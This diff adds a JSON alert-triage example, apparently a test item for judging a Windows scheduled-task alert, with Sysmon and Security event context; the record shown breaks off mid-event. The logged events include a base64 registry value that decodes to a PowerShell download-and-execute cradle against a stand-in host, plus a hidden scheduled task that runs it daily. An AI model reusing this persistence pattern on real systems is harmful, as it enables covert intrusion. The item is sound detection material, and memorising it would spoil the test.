@@ -1,0 +1,1165 @@
+{
+  "example_id": "b57a35259cad042c95e7365b92b5b7e7fcb13109cae6f213d385657e9d416e12",
+  "inputs": {
+    "alert": {
+      "event.action": "Process creation",
+      "event.category": [
+        "process"
+      ],
+      "event.code": "1",
+      "event.type": [
+        "start"
+      ],
+      "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+      "kibana.alert.original_time": "2026-12-11T19:49:41.414Z",
+      "kibana.alert.reason": "process event with process cmd.exe, parent process powershell.exe, by dmorgan on 40e192a9-6afd-411c-9b35-a2071a159fbf created low alert Local Scheduled Task Creation.",
+      "kibana.alert.risk_score": 21,
+      "kibana.alert.rule.description": "Indicates the creation of a scheduled task. Adversaries can use these to establish persistence, move laterally, and/or escalate privileges.",
+      "kibana.alert.rule.name": "Local Scheduled Task Creation",
+      "kibana.alert.rule.threat": [
+        {
+          "framework": "MITRE ATT&CK",
+          "technique": [
+            {
+              "reference": "https://attack.mitre.org/techniques/T1053/",
+              "name": "Scheduled Task/Job",
+              "subtechnique": [
+                {
+                  "reference": "https://attack.mitre.org/techniques/T1053/005/",
+                  "name": "Scheduled Task",
+                  "id": "T1053.005"
+                }
+              ],
+              "id": "T1053"
+            }
+          ],
+          "tactic": {
+            "reference": "https://attack.mitre.org/tactics/TA0003/",
+            "name": "Persistence",
+            "id": "TA0003"
+          }
+        }
+      ],
+      "kibana.alert.severity": "low",
+      "process.command_line": "\"C:\\Windows\\System32\\cmd.exe\" /c C:\\ProgramData\\FieldDiag\\reg_task.cmd ",
+      "process.entity_id": "{6C5FE7FC-53D5-6B1C-AC01-000000000100}",
+      "process.executable": "C:\\Windows\\System32\\cmd.exe",
+      "process.name": "cmd.exe",
+      "process.parent.command_line": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -NoProfile -ExecutionPolicy Bypass -File C:\\ProgramData\\FieldDiag\\collector.ps1 -RunId 4f0088f8-58c1-4a56-831b-e1ac8105fffc -SetupWaitMinutes 12 -GapMinutes 7 -Relaunched",
+      "process.parent.entity_id": "{6C5FE7FC-4F58-6B1C-9B01-000000000100}",
+      "process.parent.executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "process.parent.name": "powershell.exe",
+      "process.pid": 7912,
+      "rule.name": "technique_id=T1059.003,technique_name=Windows Command Shell",
+      "user.domain": "40E192A9-6AFD-4",
+      "user.id": "S-1-5-18",
+      "user.name": "dmorgan",
+      "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+      "winlog.event_id": "1"
+    },
+    "triggering_events": [],
+    "context": {
+      "window_minutes": 5,
+      "event_codes": [
+        "1",
+        "3",
+        "8",
+        "11",
+        "12",
+        "13",
+        "14",
+        "22",
+        "4688",
+        "4698",
+        "4702",
+        "4104"
+      ],
+      "events": [
+        {
+          "@timestamp": "2026-12-11T19:46:01.616Z",
+          "event.action": "Process creation",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "1",
+          "event.type": [
+            "start"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.command_line": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -NoProfile -ExecutionPolicy Bypass -File C:\\ProgramData\\Kestrel\\kestrelcare.ps1 -Mode Inventory -RunId 0519bc8c-24cb-4fd2-99c3-75538a9267f1",
+          "process.entity_id": "{6C5FE7FC-52F9-6B1C-A201-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "process.name": "powershell.exe",
+          "process.parent.command_line": "C:\\Windows\\system32\\svchost.exe -k netsvcs -p",
+          "process.parent.entity_id": "{6C5FE7FC-2F91-6B1B-1000-000000000100}",
+          "process.parent.executable": "C:\\Windows\\System32\\svchost.exe",
+          "process.parent.name": "svchost.exe",
+          "process.pid": 2888,
+          "rule.name": "technique_id=T1059.001,technique_name=PowerShell",
+          "user.domain": "NT AUTHORITY",
+          "user.id": "S-1-5-18",
+          "user.name": "SYSTEM",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "1"
+        },
+        {
+          "@timestamp": "2026-12-11T19:46:01.616Z",
+          "event.action": "created-process",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "4688",
+          "event.type": [
+            "start"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.command_line": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -NoProfile -ExecutionPolicy Bypass -File C:\\ProgramData\\Kestrel\\kestrelcare.ps1 -Mode Inventory -RunId 0519bc8c-24cb-4fd2-99c3-75538a9267f1",
+          "process.executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "process.name": "powershell.exe",
+          "process.parent.executable": "C:\\Windows\\System32\\svchost.exe",
+          "process.parent.name": "svchost.exe",
+          "process.pid": 2888,
+          "user.domain": "WORKGROUP",
+          "user.id": "S-1-5-18",
+          "user.name": "40E192A9-6AFD-4$",
+          "winlog.channel": "Security",
+          "winlog.event_id": "4688"
+        },
+        {
+          "@timestamp": "2026-12-11T19:46:01.629Z",
+          "event.action": "created-process",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "4688",
+          "event.type": [
+            "start"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.command_line": "\\??\\C:\\Windows\\system32\\conhost.exe 0xffffffff -ForceV1",
+          "process.executable": "C:\\Windows\\System32\\conhost.exe",
+          "process.name": "conhost.exe",
+          "process.parent.executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "process.parent.name": "powershell.exe",
+          "process.pid": 2448,
+          "user.domain": "WORKGROUP",
+          "user.id": "S-1-5-18",
+          "user.name": "40E192A9-6AFD-4$",
+          "winlog.channel": "Security",
+          "winlog.event_id": "4688"
+        },
+        {
+          "@timestamp": "2026-12-11T19:46:02.123Z",
+          "event.action": "FileCreate",
+          "event.category": [
+            "file"
+          ],
+          "event.code": "11",
+          "event.type": [
+            "creation"
+          ],
+          "file.path": "C:\\Windows\\SystemTemp\\__PSScriptPolicyTest_pswvnl5m.w3l.ps1",
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-52F9-6B1C-A201-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "process.name": "powershell.exe",
+          "process.pid": 2888,
+          "rule.name": "technique_id=T1059.001,technique_name=PowerShell",
+          "user.domain": "NT AUTHORITY",
+          "user.id": "S-1-5-18",
+          "user.name": "SYSTEM",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "11"
+        },
+        {
+          "@timestamp": "2026-12-11T19:46:02.139Z",
+          "event.action": "FileCreate",
+          "event.category": [
+            "file"
+          ],
+          "event.code": "11",
+          "event.type": [
+            "creation"
+          ],
+          "file.path": "C:\\Windows\\SystemTemp\\__PSScriptPolicyTest_zlwufmvm.4q3.psm1",
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-52F9-6B1C-A201-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "process.name": "powershell.exe",
+          "process.pid": 2888,
+          "rule.name": "technique_id=T1574.010,technique_name=Services File Permissions Weakness",
+          "user.domain": "NT AUTHORITY",
+          "user.id": "S-1-5-18",
+          "user.name": "SYSTEM",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "11"
+        },
+        {
+          "@timestamp": "2026-12-11T19:46:03.837Z",
+          "event.action": "created-process",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "4688",
+          "event.type": [
+            "start"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.command_line": "\"C:\\Windows\\System32\\whoami.exe\" /all ",
+          "process.executable": "C:\\Windows\\System32\\whoami.exe",
+          "process.name": "whoami.exe",
+          "process.parent.executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "process.parent.name": "powershell.exe",
+          "process.pid": 2552,
+          "user.domain": "WORKGROUP",
+          "user.id": "S-1-5-18",
+          "user.name": "40E192A9-6AFD-4$",
+          "winlog.channel": "Security",
+          "winlog.event_id": "4688"
+        },
+        {
+          "@timestamp": "2026-12-11T19:46:03.837Z",
+          "event.action": "Process creation",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "1",
+          "event.type": [
+            "start"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.command_line": "\"C:\\Windows\\System32\\whoami.exe\" /all ",
+          "process.entity_id": "{6C5FE7FC-52FB-6B1C-A401-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\whoami.exe",
+          "process.name": "whoami.exe",
+          "process.parent.command_line": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -NoProfile -ExecutionPolicy Bypass -File C:\\ProgramData\\Kestrel\\kestrelcare.ps1 -Mode Inventory -RunId 0519bc8c-24cb-4fd2-99c3-75538a9267f1",
+          "process.parent.entity_id": "{6C5FE7FC-52F9-6B1C-A201-000000000100}",
+          "process.parent.executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "process.parent.name": "powershell.exe",
+          "process.pid": 2552,
+          "rule.name": "technique_id=T1033,technique_name=System Owner/User Discovery",
+          "user.domain": "NT AUTHORITY",
+          "user.id": "S-1-5-18",
+          "user.name": "SYSTEM",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "1"
+        },
+        {
+          "@timestamp": "2026-12-11T19:46:03.847Z",
+          "event.action": "created-process",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "4688",
+          "event.type": [
+            "start"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.command_line": "\\??\\C:\\Windows\\system32\\conhost.exe 0xffffffff -ForceV1",
+          "process.executable": "C:\\Windows\\System32\\conhost.exe",
+          "process.name": "conhost.exe",
+          "process.parent.executable": "C:\\Windows\\System32\\whoami.exe",
+          "process.parent.name": "whoami.exe",
+          "process.pid": 3788,
+          "user.domain": "WORKGROUP",
+          "user.id": "S-1-5-18",
+          "user.name": "40E192A9-6AFD-4$",
+          "winlog.channel": "Security",
+          "winlog.event_id": "4688"
+        },
+        {
+          "@timestamp": "2026-12-11T19:46:04.863Z",
+          "event.action": "created-process",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "4688",
+          "event.type": [
+            "start"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.command_line": "\"C:\\Windows\\System32\\net.exe\" localgroup administrators ",
+          "process.executable": "C:\\Windows\\System32\\net.exe",
+          "process.name": "net.exe",
+          "process.parent.executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "process.parent.name": "powershell.exe",
+          "process.pid": 7248,
+          "user.domain": "WORKGROUP",
+          "user.id": "S-1-5-18",
+          "user.name": "40E192A9-6AFD-4$",
+          "winlog.channel": "Security",
+          "winlog.event_id": "4688"
+        },
+        {
+          "@timestamp": "2026-12-11T19:46:04.863Z",
+          "event.action": "Process creation",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "1",
+          "event.type": [
+            "start"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.command_line": "\"C:\\Windows\\System32\\net.exe\" localgroup administrators ",
+          "process.entity_id": "{6C5FE7FC-52FC-6B1C-A601-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\net.exe",
+          "process.name": "net.exe",
+          "process.parent.command_line": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -NoProfile -ExecutionPolicy Bypass -File C:\\ProgramData\\Kestrel\\kestrelcare.ps1 -Mode Inventory -RunId 0519bc8c-24cb-4fd2-99c3-75538a9267f1",
+          "process.parent.entity_id": "{6C5FE7FC-52F9-6B1C-A201-000000000100}",
+          "process.parent.executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "process.parent.name": "powershell.exe",
+          "process.pid": 7248,
+          "rule.name": "technique_id=T1018,technique_name=Remote System Discovery",
+          "user.domain": "NT AUTHORITY",
+          "user.id": "S-1-5-18",
+          "user.name": "SYSTEM",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "1"
+        },
+        {
+          "@timestamp": "2026-12-11T19:46:04.871Z",
+          "event.action": "created-process",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "4688",
+          "event.type": [
+            "start"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.command_line": "\\??\\C:\\Windows\\system32\\conhost.exe 0xffffffff -ForceV1",
+          "process.executable": "C:\\Windows\\System32\\conhost.exe",
+          "process.name": "conhost.exe",
+          "process.parent.executable": "C:\\Windows\\System32\\net.exe",
+          "process.parent.name": "net.exe",
+          "process.pid": 3904,
+          "user.domain": "WORKGROUP",
+          "user.id": "S-1-5-18",
+          "user.name": "40E192A9-6AFD-4$",
+          "winlog.channel": "Security",
+          "winlog.event_id": "4688"
+        },
+        {
+          "@timestamp": "2026-12-11T19:46:04.902Z",
+          "event.action": "created-process",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "4688",
+          "event.type": [
+            "start"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.command_line": "C:\\Windows\\system32\\net1 localgroup administrators ",
+          "process.executable": "C:\\Windows\\System32\\net1.exe",
+          "process.name": "net1.exe",
+          "process.parent.executable": "C:\\Windows\\System32\\net.exe",
+          "process.parent.name": "net.exe",
+          "process.pid": 3300,
+          "user.domain": "WORKGROUP",
+          "user.id": "S-1-5-18",
+          "user.name": "40E192A9-6AFD-4$",
+          "winlog.channel": "Security",
+          "winlog.event_id": "4688"
+        },
+        {
+          "@timestamp": "2026-12-11T19:46:04.902Z",
+          "event.action": "Process creation",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "1",
+          "event.type": [
+            "start"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.command_line": "C:\\Windows\\system32\\net1 localgroup administrators ",
+          "process.entity_id": "{6C5FE7FC-52FC-6B1C-A801-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\net1.exe",
+          "process.name": "net1.exe",
+          "process.parent.command_line": "\"C:\\Windows\\System32\\net.exe\" localgroup administrators ",
+          "process.parent.entity_id": "{6C5FE7FC-52FC-6B1C-A601-000000000100}",
+          "process.parent.executable": "C:\\Windows\\System32\\net.exe",
+          "process.parent.name": "net.exe",
+          "process.pid": 3300,
+          "rule.name": "technique_id=T1018,technique_name=Remote System Discovery",
+          "user.domain": "NT AUTHORITY",
+          "user.id": "S-1-5-18",
+          "user.name": "SYSTEM",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "1"
+        },
+        {
+          "@timestamp": "2026-12-11T19:46:06.053Z",
+          "event.action": "Execute a Remote Command",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "4104",
+          "event.type": [
+            "info"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "powershell.file.script_block_text": "$global:?",
+          "user.id": "S-1-5-18",
+          "winlog.channel": "Microsoft-Windows-PowerShell/Operational",
+          "winlog.event_id": "4104"
+        },
+        {
+          "@timestamp": "2026-12-11T19:46:06.059Z",
+          "event.action": "FileCreate",
+          "event.category": [
+            "file"
+          ],
+          "event.code": "11",
+          "event.type": [
+            "creation"
+          ],
+          "file.path": "C:\\Windows\\System32\\config\\systemprofile\\AppData\\Local\\Microsoft\\Windows\\PowerShell\\StartupProfileData-NonInteractive",
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-52F9-6B1C-A201-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "process.name": "powershell.exe",
+          "process.pid": 2888,
+          "rule.name": "technique_id=T1547.001,technique_name=Registry Run Keys / Startup Folder",
+          "user.domain": "NT AUTHORITY",
+          "user.id": "S-1-5-18",
+          "user.name": "SYSTEM",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "11"
+        },
+        {
+          "@timestamp": "2026-12-11T19:47:25.362Z",
+          "event.action": "created-process",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "4688",
+          "event.type": [
+            "start"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.command_line": "C:\\Windows\\system32\\svchost.exe -k GPSvcGroup",
+          "process.executable": "C:\\Windows\\System32\\svchost.exe",
+          "process.name": "svchost.exe",
+          "process.parent.executable": "C:\\Windows\\System32\\services.exe",
+          "process.parent.name": "services.exe",
+          "process.pid": 7200,
+          "user.domain": "WORKGROUP",
+          "user.id": "S-1-5-18",
+          "user.name": "40E192A9-6AFD-4$",
+          "winlog.channel": "Security",
+          "winlog.event_id": "4688"
+        },
+        {
+          "@timestamp": "2026-12-11T19:49:40.353Z",
+          "event.action": "created-process",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "4688",
+          "event.type": [
+            "start"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.command_line": "\"C:\\Windows\\System32\\reg.exe\" add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\HealthSvc /v Data /t REG_SZ /d SUVYIChOZXctT2JqZWN0IE5ldC5XZWJDbGllbnQpLkRvd25sb2FkU3RyaW5nKCdodHRwczovL2Nkbi1hc3NldHMtMDcuaW52YWxpZC9qcy9hcHAubWluLmpzJyk= /f ",
+          "process.executable": "C:\\Windows\\System32\\reg.exe",
+          "process.name": "reg.exe",
+          "process.parent.executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "process.parent.name": "powershell.exe",
+          "process.pid": 5336,
+          "user.domain": "40E192A9-6AFD-4",
+          "user.id": "S-1-5-21-2047949552-857980807-821054962-504",
+          "user.name": "dmorgan",
+          "winlog.channel": "Security",
+          "winlog.event_id": "4688"
+        },
+        {
+          "@timestamp": "2026-12-11T19:49:40.362Z",
+          "event.action": "RegistryEvent (Value Set)",
+          "event.category": [
+            "configuration",
+            "registry"
+          ],
+          "event.code": "13",
+          "event.type": [
+            "change"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-53D4-6B1C-AA01-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\reg.exe",
+          "process.name": "reg.exe",
+          "process.pid": 5336,
+          "registry.data.strings": [
+            "Binary Data"
+          ],
+          "registry.path": "HKLM\\System\\CurrentControlSet\\Services\\bam\\State\\UserSettings\\S-1-5-21-2047949552-857980807-821054962-504\\\\Device\\HarddiskVolume2\\Windows\\System32\\conhost.exe",
+          "user.domain": "40E192A9-6AFD-4",
+          "user.id": "S-1-5-18",
+          "user.name": "dmorgan",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "13"
+        },
+        {
+          "@timestamp": "2026-12-11T19:49:40.365Z",
+          "event.action": "created-process",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "4688",
+          "event.type": [
+            "start"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.command_line": "\\??\\C:\\Windows\\system32\\conhost.exe 0xffffffff -ForceV1",
+          "process.executable": "C:\\Windows\\System32\\conhost.exe",
+          "process.name": "conhost.exe",
+          "process.parent.executable": "C:\\Windows\\System32\\reg.exe",
+          "process.parent.name": "reg.exe",
+          "process.pid": 1708,
+          "user.domain": "40E192A9-6AFD-4",
+          "user.id": "S-1-5-21-2047949552-857980807-821054962-504",
+          "user.name": "dmorgan",
+          "winlog.channel": "Security",
+          "winlog.event_id": "4688"
+        },
+        {
+          "@timestamp": "2026-12-11T19:49:40.410Z",
+          "event.action": "RegistryEvent (Value Set)",
+          "event.category": [
+            "configuration",
+            "registry"
+          ],
+          "event.code": "13",
+          "event.type": [
+            "change"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-53D4-6B1C-AB01-000000000100}",
+          "process.executable": "C:\\Windows\\system32\\conhost.exe",
+          "process.name": "conhost.exe",
+          "process.pid": 1708,
+          "registry.data.strings": [
+            "Binary Data"
+          ],
+          "registry.path": "HKLM\\System\\CurrentControlSet\\Services\\bam\\State\\UserSettings\\S-1-5-21-2047949552-857980807-821054962-504\\\\Device\\HarddiskVolume2\\Windows\\System32\\conhost.exe",
+          "user.domain": "40E192A9-6AFD-4",
+          "user.id": "S-1-5-18",
+          "user.name": "dmorgan",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "13"
+        },
+        {
+          "@timestamp": "2026-12-11T19:49:41.391Z",
+          "event.action": "FileCreate",
+          "event.category": [
+            "file"
+          ],
+          "event.code": "11",
+          "event.type": [
+            "creation"
+          ],
+          "file.path": "C:\\ProgramData\\FieldDiag\\reg_task.cmd",
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-4F58-6B1C-9B01-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "process.name": "powershell.exe",
+          "process.pid": 3404,
+          "user.domain": "40E192A9-6AFD-4",
+          "user.id": "S-1-5-18",
+          "user.name": "dmorgan",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "11"
+        },
+        {
+          "@timestamp": "2026-12-11T19:49:41.412Z",
+          "event.action": "RegistryEvent (Value Set)",
+          "event.category": [
+            "configuration",
+            "registry"
+          ],
+          "event.code": "13",
+          "event.type": [
+            "change"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-4F58-6B1C-9B01-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "process.name": "powershell.exe",
+          "process.pid": 3404,
+          "registry.data.strings": [
+            "Binary Data"
+          ],
+          "registry.path": "HKLM\\System\\CurrentControlSet\\Services\\bam\\State\\UserSettings\\S-1-5-21-2047949552-857980807-821054962-504\\\\Device\\HarddiskVolume2\\Windows\\System32\\cmd.exe",
+          "user.domain": "40E192A9-6AFD-4",
+          "user.id": "S-1-5-18",
+          "user.name": "dmorgan",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "13"
+        },
+        {
+          "@timestamp": "2026-12-11T19:49:41.414Z",
+          "event.action": "created-process",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "4688",
+          "event.type": [
+            "start"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.command_line": "\"C:\\Windows\\System32\\cmd.exe\" /c C:\\ProgramData\\FieldDiag\\reg_task.cmd ",
+          "process.executable": "C:\\Windows\\System32\\cmd.exe",
+          "process.name": "cmd.exe",
+          "process.parent.executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "process.parent.name": "powershell.exe",
+          "process.pid": 7912,
+          "user.domain": "40E192A9-6AFD-4",
+          "user.id": "S-1-5-21-2047949552-857980807-821054962-504",
+          "user.name": "dmorgan",
+          "winlog.channel": "Security",
+          "winlog.event_id": "4688"
+        },
+        {
+          "@timestamp": "2026-12-11T19:49:41.424Z",
+          "event.action": "RegistryEvent (Value Set)",
+          "event.category": [
+            "configuration",
+            "registry"
+          ],
+          "event.code": "13",
+          "event.type": [
+            "change"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-53D5-6B1C-AC01-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\cmd.exe",
+          "process.name": "cmd.exe",
+          "process.pid": 7912,
+          "registry.data.strings": [
+            "Binary Data"
+          ],
+          "registry.path": "HKLM\\System\\CurrentControlSet\\Services\\bam\\State\\UserSettings\\S-1-5-21-2047949552-857980807-821054962-504\\\\Device\\HarddiskVolume2\\Windows\\System32\\conhost.exe",
+          "user.domain": "40E192A9-6AFD-4",
+          "user.id": "S-1-5-18",
+          "user.name": "dmorgan",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "13"
+        },
+        {
+          "@timestamp": "2026-12-11T19:49:41.426Z",
+          "event.action": "created-process",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "4688",
+          "event.type": [
+            "start"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.command_line": "\\??\\C:\\Windows\\system32\\conhost.exe 0xffffffff -ForceV1",
+          "process.executable": "C:\\Windows\\System32\\conhost.exe",
+          "process.name": "conhost.exe",
+          "process.parent.executable": "C:\\Windows\\System32\\cmd.exe",
+          "process.parent.name": "cmd.exe",
+          "process.pid": 4388,
+          "user.domain": "40E192A9-6AFD-4",
+          "user.id": "S-1-5-21-2047949552-857980807-821054962-504",
+          "user.name": "dmorgan",
+          "winlog.channel": "Security",
+          "winlog.event_id": "4688"
+        },
+        {
+          "@timestamp": "2026-12-11T19:49:41.517Z",
+          "event.action": "created-process",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "4688",
+          "event.type": [
+            "start"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.command_line": "schtasks.exe  /Create /F /TN \"SvcHealthCheck\" /TR \"powershell.exe -windowstyle hidden -c IEX([System.Text.Encoding]::ASCII.GetString([System.Convert]::FromBase64String((Get-ItemProperty -Path 'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\HealthSvc').Data)))\" /sc daily /st 07:45",
+          "process.executable": "C:\\Windows\\System32\\schtasks.exe",
+          "process.name": "schtasks.exe",
+          "process.parent.executable": "C:\\Windows\\System32\\cmd.exe",
+          "process.parent.name": "cmd.exe",
+          "process.pid": 3960,
+          "user.domain": "40E192A9-6AFD-4",
+          "user.id": "S-1-5-21-2047949552-857980807-821054962-504",
+          "user.name": "dmorgan",
+          "winlog.channel": "Security",
+          "winlog.event_id": "4688"
+        },
+        {
+          "@timestamp": "2026-12-11T19:49:41.517Z",
+          "event.action": "Process creation",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "1",
+          "event.type": [
+            "start"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.command_line": "schtasks.exe  /Create /F /TN \"SvcHealthCheck\" /TR \"powershell.exe -windowstyle hidden -c IEX([System.Text.Encoding]::ASCII.GetString([System.Convert]::FromBase64String((Get-ItemProperty -Path 'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\HealthSvc').Data)))\" /sc daily /st 07:45",
+          "process.entity_id": "{6C5FE7FC-53D5-6B1C-AE01-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\schtasks.exe",
+          "process.name": "schtasks.exe",
+          "process.parent.command_line": "\"C:\\Windows\\System32\\cmd.exe\" /c C:\\ProgramData\\FieldDiag\\reg_task.cmd ",
+          "process.parent.entity_id": "{6C5FE7FC-53D5-6B1C-AC01-000000000100}",
+          "process.parent.executable": "C:\\Windows\\System32\\cmd.exe",
+          "process.parent.name": "cmd.exe",
+          "process.pid": 3960,
+          "rule.name": "technique_id=T1053.005,technique_name=Scheduled Task",
+          "user.domain": "40E192A9-6AFD-4",
+          "user.id": "S-1-5-18",
+          "user.name": "dmorgan",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "1"
+        },
+        {
+          "@timestamp": "2026-12-11T19:49:41.530Z",
+          "event.action": "RegistryEvent (Value Set)",
+          "event.category": [
+            "configuration",
+            "registry"
+          ],
+          "event.code": "13",
+          "event.type": [
+            "change"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-2F91-6B1B-1000-000000000100}",
+          "process.executable": "C:\\Windows\\system32\\svchost.exe",
+          "process.name": "svchost.exe",
+          "process.pid": 1168,
+          "registry.data.strings": [
+            "Binary Data"
+          ],
+          "registry.path": "HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Schedule\\TaskCache\\Tree\\SvcHealthCheck\\SD",
+          "rule.name": "technique_id=T1053,technique_name=Scheduled Task/Job",
+          "user.domain": "NT AUTHORITY",
+          "user.id": "S-1-5-18",
+          "user.name": "SYSTEM",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "13"
+        },
+        {
+          "@timestamp": "2026-12-11T19:49:41.530Z",
+          "event.action": "RegistryEvent (Value Set)",
+          "event.category": [
+            "configuration",
+            "registry"
+          ],
+          "event.code": "13",
+          "event.type": [
+            "change"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-2F91-6B1B-1000-000000000100}",
+          "process.executable": "C:\\Windows\\system32\\svchost.exe",
+          "process.name": "svchost.exe",
+          "process.pid": 1168,
+          "registry.data.strings": [
+            "{76317B83-94B7-4B2A-93FA-79BEFC0B8297}"
+          ],
+          "registry.path": "HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Schedule\\TaskCache\\Tree\\SvcHealthCheck\\Id",
